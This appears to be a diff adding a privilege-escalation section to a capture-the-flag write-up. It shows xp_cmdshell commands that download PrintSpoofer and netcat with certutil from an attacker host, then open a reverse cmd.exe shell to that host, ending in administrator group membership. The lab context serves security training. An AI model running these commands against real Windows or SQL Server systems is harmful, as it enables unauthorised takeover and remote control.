@@ -248,6 +248,47 @@ PASS='NewPass123!'
 
 ## Privilege Escalation 
 
+#### Upload the spoofer and nc ,and Execute
+
+```
+SQL (HACK\alice.wonderland  dbo@master)> EXEC xp_cmdshell 'certutil -urlcache -split -f http://10.200.148.210/PrintSpoofer64.exe C:\Users\Public\PrintSpoofer.exe'; 
+output                                                
+---------------------------------------------------   
+****  Online  ****                                    
+  0000  ...                                           
+  6a00                                                
+CertUtil: -URLCache command completed successfully.   
+NULL                                                  
+SQL (HACK\alice.wonderland  dbo@master)> EXEC xp_cmdshell 'certutil -urlcache -split -f http://10.200.148.210/nc.exe C:\Users\Public\nc.exe'; 
+output                                                
+---------------------------------------------------   
+****  Online  ****                                    
+  0000  ...                                           
+  e800                                                
+CertUtil: -URLCache command completed successfully.   
+NULL                                                  
+SQL (HACK\alice.wonderland  dbo@master)> EXEC xp_cmdshell 'C:\Users\Public\PrintSpoofer.exe -c "C:\Windows\System32\cmd.exe /c C:\Users\Public\nc.exe 10.200.148.210 443 -e cmd.exe"'; 
+output                                        
+-------------------------------------------   
+[+] Found privilege: SeImpersonatePrivilege   
+[+] Named pipe listening...                   
+[+] CreateProcessAsUser() OK  
+```
+
+#### Get the administrator privilege
+
+```
+c:\Users\Administrator\Desktop>whoami /groups
+whoami /groups
+
+GROUP INFORMATION
+-----------------
+
+Group Name                                  Type             SID                                            Attributes                                                     
+=========================================== ================ ============================================== ===============================================================
+BUILTIN\Administrators                      Alias            S-1-5-32-544                                   Enabled by default, Enabled group, Group owner                 
+
+```
 ## Flags  
 
 **Try youself**
